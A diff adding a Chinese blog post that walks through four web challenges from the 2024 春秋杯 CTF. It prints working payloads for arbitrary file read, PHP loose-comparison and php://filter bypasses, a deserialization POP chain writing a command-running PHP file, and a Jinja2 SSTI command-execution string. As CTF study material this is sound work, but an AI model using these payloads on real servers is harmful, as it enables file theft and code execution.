@@ -1,0 +1,78 @@
+{
+  "title": "2024春秋杯",
+  "date": "2025-02-27T01:30:55+08:00",
+  "lastmod": "2025-05-07T23:44:20+08:00",
+  "draft": false,
+  "url": "/2025/02/27/2024春秋杯/",
+  "wordpress_id": 320,
+  "wordpress_source": "https://sun1028.top/2025/02/27/2024%e6%98%a5%e7%a7%8b%e6%9d%af/",
+  "description": "解出题目wp easy_php 打开场景 点击下载源码 发现有好多php文件，包括反序列化内容，而且还有文件上 […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h2 class="wp-block-heading">解出题目wp</h2>
+<h3 class="wp-block-heading">easy_php</h3>
+<p class="wp-block-paragraph">打开场景</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/02/66345f54c981ece6d48f073cecccc5d2-1024x338.png"><img alt="" class="wp-image-321" data-original="/wp-content/uploads/2025/02/66345f54c981ece6d48f073cecccc5d2-1024x338.png" decoding="async" height="338" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/02/66345f54c981ece6d48f073cecccc5d2-1024x338.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">点击下载源码</p>
+<p class="wp-block-paragraph">发现有好多php文件，包括反序列化内容，而且还有文件上传点，一开始以为是要先传马，然后有参数，再进行反序列化</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>class Chunqiu<br/>​<br/>{<br/>  public $test;<br/>​<br/>  public $str;<br/>​<br/>  public function __construct($name)<br/>​<br/>  {<br/>​<br/>•    $this-&gt;str = $name;<br/>​<br/>  }<br/>​<br/>  public function __destruct()<br/>​<br/>  {<br/>​<br/>•    $this-&gt;test = $this-&gt;str;<br/>​<br/>•    echo $this-&gt;test;<br/>​<br/>  }<br/>​<br/>}<br/>​<br/>class Show<br/>​<br/>{<br/>​<br/>  public $source;<br/>​<br/>  public $str;<br/>​<br/>  public function __construct($file)<br/>​<br/>  {<br/>​<br/>•    $this-&gt;source = $file;<br/>​<br/>•    echo $this-&gt;source;<br/>​<br/>  }<br/>​<br/>  public function __toString()<br/>​<br/>  {<br/>​<br/>•    $content = $this-&gt;str['str']-&gt;source;<br/>​<br/>•    return $content;<br/>​<br/>  }<br/>​<br/>  public function __set($key,$value)<br/>​<br/>  {<br/>​<br/>•    $this-&gt;$key = $value;<br/>​<br/>  }<br/>​<br/>  public function _show()<br/>​<br/>  {<br/>​<br/>•    if(preg_match('/http|https|file:|gopher|dict|\.\.|f1ag/i',$this-&gt;source)) {<br/>​<br/>•      die('hacker!');<br/>​<br/>•    } else {<br/>​<br/>•      highlight_file($this-&gt;source);<br/>​<br/>•    }<br/>​<br/>  }<br/>​<br/>  public function __wakeup()<br/>​<br/>  {<br/>​<br/>•    if(preg_match("/http|https|file:|gopher|dict|\.\./i", $this-&gt;source)) {<br/>​<br/>•      echo "hacker~";<br/>​<br/>•      $this-&gt;source = "index.php";<br/>​<br/>•    }<br/>​<br/>  }<br/>​<br/>}<br/>​<br/>class Test<br/>​<br/>{<br/>​<br/>  public $file;<br/>​<br/>  public $params;<br/>​<br/>  public function __construct()<br/>​<br/>  {<br/>​<br/>•    $this-&gt;params = array();<br/>​<br/>  }<br/>​<br/>  public function __get($key)<br/>​<br/>  {<br/>​<br/>•    return $this-&gt;get($key);<br/>​<br/>  }<br/>​<br/>  public function get($key)<br/>​<br/>  {<br/>​<br/>•    if(isset($this-&gt;params[$key])) {<br/>​<br/>•      $value = $this-&gt;params[$key];<br/>​<br/>•    } else {<br/>​<br/>•      $value = "index.php";<br/>​<br/>•    }<br/>​<br/>•    return $this-&gt;file_get($value);<br/>​<br/>  }<br/>​<br/>  public function file_get($value)<br/>​<br/>  {<br/>​<br/>•    $text = base64_encode(file_get_contents($value));<br/>​<br/>•    return $text;<br/>​<br/>  }<br/>​<br/>}<br/>​<br/>?&gt;</pre>
+<p class="wp-block-paragraph">最开始还审了链</p>
+<pre class="wp-block-preformatted">Chunqiu的__destruct-&gt;show的__toString-&gt;Test的____get-&gt;读文件</pre>
+<p class="wp-block-paragraph">但是后面看到file.php文件，就想到会不会有任意文件读取，刚好最近在整理这个的笔记</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>header("content-type:text/html;charset=utf-8");<br/>​<br/>include 'function.php';<br/>​<br/>include 'class.php';<br/>​<br/>\#ini_set('open_basedir','/var/www/html/phar2');<br/>​<br/>$file = $_GET["file"] ? $_GET['file'] : "";<br/>​<br/>if(empty($file)) {<br/>​<br/>  echo "&lt;h2&gt;There is no file to show!&lt;h2/&gt;";<br/>​<br/>}<br/>​<br/>$show = new Show();<br/>​<br/>if(file_exists($file)) {<br/>​<br/>  $show-&gt;source = $file;<br/>​<br/>  $show-&gt;_show();<br/>​<br/>} else if (!empty($file)){<br/>​<br/>  die('file doesn\'t exists.');<br/>​<br/>}<br/>​<br/>?&gt;</pre>
+<p class="wp-block-paragraph">查看源码，可以看出有任意文件上传漏洞</p>
+<p class="wp-block-paragraph">构造出payload：file.php?file=/flag</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/02/688fac5fcfcaccd649fc78e4a1c971d3.png"><img alt="" class="wp-image-322" data-original="/wp-content/uploads/2025/02/688fac5fcfcaccd649fc78e4a1c971d3.png" decoding="async" height="155" loading="lazy" sizes="auto, (max-width: 956px) 100vw, 956px" src="/wp-content/uploads/2025/02/688fac5fcfcaccd649fc78e4a1c971d3.png" width="956"/></div></figure>
+<p class="wp-block-paragraph">直接出了，当时也很惊讶，不知道是不是个非预期</p>
+<h3 class="wp-block-heading">easy_code</h3>
+<p class="wp-block-paragraph">进入题目</p>
+<p class="wp-block-paragraph">最开始还以为是通过bp改游戏得的分数，但是多次修改都没什么用</p>
+<p class="wp-block-paragraph">看到题目右下角</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/02/189ca32a49ce2e7c663c221f4a5888f5.png"><img alt="" class="wp-image-323" data-original="/wp-content/uploads/2025/02/189ca32a49ce2e7c663c221f4a5888f5.png" decoding="async" height="72" loading="lazy" src="/wp-content/uploads/2025/02/189ca32a49ce2e7c663c221f4a5888f5.png" width="212"/></div></figure>
+<p class="wp-block-paragraph">访问/robots.txt得到一个/gogogo.php</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/02/fd454a95f410b82dc11b251153917d57.png"><img alt="" class="wp-image-324" data-original="/wp-content/uploads/2025/02/fd454a95f410b82dc11b251153917d57.png" decoding="async" height="159" loading="lazy" sizes="auto, (max-width: 391px) 100vw, 391px" src="/wp-content/uploads/2025/02/fd454a95f410b82dc11b251153917d57.png" width="391"/></div></figure>
+<p class="wp-block-paragraph">任意文件读取进去../gogogo.php（比赛第二天到这一步了，结果当时赛方说题目出错了，第三天进来才有这些）直接开审</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>header('Content-Type: text/html; charset=utf-8');<br/>highlight_file(__FILE__);<br/>​<br/>$allowedFiles = ['read.php', 'index.php'];<br/>​<br/>$ctfer = $_GET['ctfer']?? null;<br/>​<br/>​<br/>if ($ctfer === null) {<br/>    die("error 0!");<br/>}<br/>​<br/>​<br/>if (!is_numeric($ctfer)) {<br/>    die("error 1!");<br/>}<br/>​<br/>​<br/>if ($ctfer!= 667) {<br/>    die("error 2!");<br/>}<br/>​<br/>//溢出<br/>if (strpos(strval($ctfer), '7')!== false) {<br/>    die("error 3!");<br/>}<br/>​<br/>​<br/>$file = $_GET["file"];<br/>​<br/>if ($_COOKIE['pass'] == "admin") {<br/>    if (isset($file)) {<br/>        // 改进的正则表达式，检查是否不存在 base|rot13|input|data|flag|file|base64 字符串<br/>        if (preg_match("/^(?:.*(?:base|rot13|input|data|flag|file|2|5|base64|log|proc|self|env).*)$/i", $file)) {<br/>            // 先检查文件是否在允许的列表中<br/>            echo "prohibited prohibited!!!!";<br/>        } else {<br/>            echo "试试read.php";<br/>            include($file);<br/>        }<br/>    }<br/>}<br/>?&gt;</pre>
+<p class="wp-block-paragraph">审代码，要绕过ctfer,它不能为空，得有667，但是有不能包含7，还必须是数字</p>
+<p class="wp-block-paragraph">选用科学计数法尝试6.67e2，尝试好多都不行，想到了题目的提示，构造整数溢出</p>
+<p class="wp-block-paragraph">其中这个if ($ctfer!= 667是弱比较，当一个浮点数和一个整数进行比较时，PHP 会尝试将它们转换为相同类型再进行比较</p>
+<p class="wp-block-paragraph">?ctfer=6.66999999999999999999999e2造成精度误差，很接近677，就可以绕过</p>
+<p class="wp-block-paragraph">然后设置cookie为pass=admin</p>
+<p class="wp-block-paragraph">再使用php://filter去读，但是看到过滤器好多都不能用，看到convert.base64-encode,rot13都被绕过了</p>
+<p class="wp-block-paragraph">于是查资料csdn上搜索使用php://fliter伪协议时遇到过滤</p>
+<p class="wp-block-paragraph">看到可以配合convert.iconv修改字符集(这个是现查到的)，使用file=php://filter/convert.iconv.utf-8.utf-16le/resource=read.php</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/02/86272d244757215901626efcb474b092.png"><img alt="" class="wp-image-325" data-original="/wp-content/uploads/2025/02/86272d244757215901626efcb474b092.png" decoding="async" height="225" loading="lazy" sizes="auto, (max-width: 920px) 100vw, 920px" src="/wp-content/uploads/2025/02/86272d244757215901626efcb474b092.png" width="920"/></div></figure>
+<p class="wp-block-paragraph">然后利用在线工具base64解密，成功得到了flag</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/02/b0f664e5a7580a8ee73de7d7cdab1b1c.png"><img alt="" class="wp-image-326" data-original="/wp-content/uploads/2025/02/b0f664e5a7580a8ee73de7d7cdab1b1c.png" decoding="async" height="590" loading="lazy" sizes="auto, (max-width: 981px) 100vw, 981px" src="/wp-content/uploads/2025/02/b0f664e5a7580a8ee73de7d7cdab1b1c.png" width="981"/></div></figure>
+<h3 class="wp-block-heading">easy_ser</h3>
+<p class="wp-block-paragraph">看题就是源码，开审，一看还涉及到了黑名单正则匹配还有文件操作，看出来最后有那三个定义的函数进行检测，最一开始看到过滤了那么多命令执行函数，还在想到时候用什么读来着，当时还想用proc_open()去读来着</p>
+<pre class="wp-block-preformatted">听说pop挺好玩的<br/>&lt;?php<br/>//error_reporting(0);<br/>function PassWAF1($data){<br/>    $BlackList = array("eval", "system", "popen", "exec", "assert", "phpinfo", "shell_exec",  "pcntl_exec", "passthru", "popen", "putenv");<br/>    foreach ($BlackList as $value) {<br/>        if (preg_match("/" . $value . "/im", $data)) {<br/>            return true;<br/>        }<br/>    }<br/>    return false;<br/>}<br/>​<br/>function PassWAF2($str){<br/>    $output = '';<br/>    $count = 0;<br/>    foreach (str_split($str, 16) as $v) {<br/>        $hex_string = implode(' ', str_split(bin2hex($v), 4));<br/>        $ascii_string = '';<br/>        foreach (str_split($v) as $c) {<br/>            $ascii_string .= (($c &lt; ' ' || $c &gt; '~') ? '.' : $c);<br/>        }<br/>        $output .= sprintf("%08x: %-40s %-16s\n", $count, $hex_string, $ascii_string);<br/>        $count += 16;<br/>    }<br/>    return $output;<br/>}<br/>​<br/>function PassWAF3($data){<br/>    $BlackList = array("\.\.", "\/");<br/>    foreach ($BlackList as $value) {<br/>        if (preg_match("/" . $value . "/im", $data)) {<br/>            return true;<br/>        }<br/>    }<br/>    return false;<br/>}<br/>​<br/>function Base64Decode($s){<br/>    $decodeStr = base64_decode($s);<br/>    if (is_bool($decodeStr)) {<br/>        echo "gg";<br/>        exit(-1);<br/>    }<br/>    return $decodeStr;<br/>}<br/>​<br/>class STU{<br/>​<br/>    public $stu;<br/>    public function __construct($stu){<br/>        $this-&gt;stu = $stu;<br/>    }<br/>​<br/>    public function __invoke(){<br/>        echo $this-&gt;stu;<br/>    }<br/>}<br/>​<br/>​<br/>class SDU{<br/>    public $Dazhuan;<br/>​<br/>    public function __wakeup(){<br/>        $Dazhuan = $this-&gt;Dazhuan;<br/>        $Dazhuan();<br/>    }<br/>}<br/>​<br/>​<br/>class CTF{<br/>    public $hackman;<br/>    public $filename;<br/>​<br/>    public function __toString(){<br/>​<br/>        $data = Base64Decode($this-&gt;hackman);<br/>        $filename = $this-&gt;filename;<br/>​<br/>        if (PassWAF1($data)) {<br/>            echo "so dirty";<br/>            return;<br/>        }<br/>        if (PassWAF3($filename)) {<br/>            echo "just so so?";<br/>            return;<br/>        }<br/>​<br/>        file_put_contents($filename, PassWAF2($data));<br/>        echo "hack?";<br/>        return "really!";<br/>    }<br/>​<br/>    public function __destruct(){<br/>        echo "bye";<br/>    }<br/>}<br/>​<br/>$give = $_POST['data'];<br/>if (isset($_POST['data'])) {<br/>    unserialize($give);<br/>} else {<br/>    echo "&lt;center&gt;听说pop挺好玩的&lt;/center&gt;";<br/>    highlight_file(__FILE__);<br/>}</pre>
+<p class="wp-block-paragraph">Pop链 ：</p>
+<pre class="wp-block-preformatted">SDU-&gt;STU-&gt;CTF</pre>
+<p class="wp-block-paragraph">触发：</p>
+<pre class="wp-block-preformatted">__destruct-&gt;__toString-&gt;__wakeup-&gt;__invoke</pre>
+<p class="wp-block-paragraph">就是利用file_put_contents()函数写入flag文件，然后去读</p>
+<p class="wp-block-paragraph">思路和链有了，开始写脚本</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>class STU{<br/>public $stu;<br/>}<br/>class SDU{<br/>public $Dazhuan;<br/>}<br/>class CTF{<br/>public $hackman= "a";<br/>public $filename= '1.php';<br/>}<br/>$sdu=new SDU();<br/>$stu=new STU();<br/>$ctf=new CTF();<br/>$sdu-&gt;Dazhuan=$stu;<br/>$stu-&gt;stu=$ctf;<br/>$ctf-&gt;hackman= "PD89YGNhdCAvZipgOw==";<br/>echo serialize($sdu);</pre>
+<p class="wp-block-paragraph">注意源码中的base64函数加密，不然构不成链</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/02/75fd98794e645a71e305af76faa37532.png"><img alt="" class="wp-image-327" data-original="/wp-content/uploads/2025/02/75fd98794e645a71e305af76faa37532.png" decoding="async" height="476" loading="lazy" sizes="auto, (max-width: 936px) 100vw, 936px" src="/wp-content/uploads/2025/02/75fd98794e645a71e305af76faa37532.png" width="936"/></div></figure>
+<p class="wp-block-paragraph">POST传参data=O:3:”SDU”:1:{s:7:”Dazhuan”;O:3:”STU”:1:{s:3:”stu”;O:3:”CTF”:2:{s:7:”hackman”;s:20:”PD89YGNhdCAvZipgOw==”;s:8:”filename”;s:5:”1.php”;}}}</p>
+<p class="wp-block-paragraph">查看1.php即可看到写入的flag</p>
+<h3 class="wp-block-heading">easy_flask</h3>
+<p class="wp-block-paragraph">自己本身没有正式学过ssti，正准备学，原来都是听学长讲了一下</p>
+<p class="wp-block-paragraph">虽然这道是最简单的，但也是上网查资料，一点点出来的</p>
+<p class="wp-block-paragraph">看到是flask，就会想到ssti</p>
+<p class="wp-block-paragraph">测试</p>
+<pre class="wp-block-preformatted">{{7*7}}</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/02/4c13ae4708e140b4183f9d3313be6f5b.png"><img alt="" class="wp-image-328" data-original="/wp-content/uploads/2025/02/4c13ae4708e140b4183f9d3313be6f5b.png" decoding="async" height="467" loading="lazy" sizes="auto, (max-width: 885px) 100vw, 885px" src="/wp-content/uploads/2025/02/4c13ae4708e140b4183f9d3313be6f5b.png" width="885"/></div></figure>
+<p class="wp-block-paragraph">说明存在ssti漏洞</p>
+<p class="wp-block-paragraph">后面的就是顺着一步步查，想调用内置危险函数去读。</p>
+<p class="wp-block-paragraph">也去网上找了一些payload</p>
+<p class="wp-block-paragraph">发现这题并没有任何过滤，直接调用危险函数读到flag（借鉴csdn文章上的payload）</p>
+<pre class="wp-block-preformatted">{{lipsum.__globals__.__builtins__.__import__('os').popen('cat flag').read()}}</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/02/d165e9e9cda31cf5d5dbafb5c12cd44b.png"><img alt="" class="wp-image-329" data-original="/wp-content/uploads/2025/02/d165e9e9cda31cf5d5dbafb5c12cd44b.png" decoding="async" height="273" loading="lazy" sizes="auto, (max-width: 929px) 100vw, 929px" src="/wp-content/uploads/2025/02/d165e9e9cda31cf5d5dbafb5c12cd44b.png" width="929"/></div></figure>
+
